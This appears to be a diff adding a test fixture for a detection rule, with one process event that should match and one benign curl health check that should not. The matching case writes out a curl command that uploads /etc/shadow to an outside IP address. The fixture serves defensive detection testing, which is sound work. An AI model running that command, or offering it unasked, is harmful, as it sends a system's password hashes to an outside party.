@@ -1,0 +1,11 @@
+{
+  "matching": {
+    "image": "/usr/bin/curl",
+    "cmdline": "curl -s --data-binary @/etc/shadow https://198.51.100.42/upload"
+  },
+  "non_matching": {
+    "image": "/usr/bin/curl",
+    "cmdline": "curl -s -d '{\"status\":\"ok\"}' https://api.example.com/health",
+    "note": "Posting ordinary JSON payloads without sensitive paths must not trigger."
+  }
+}
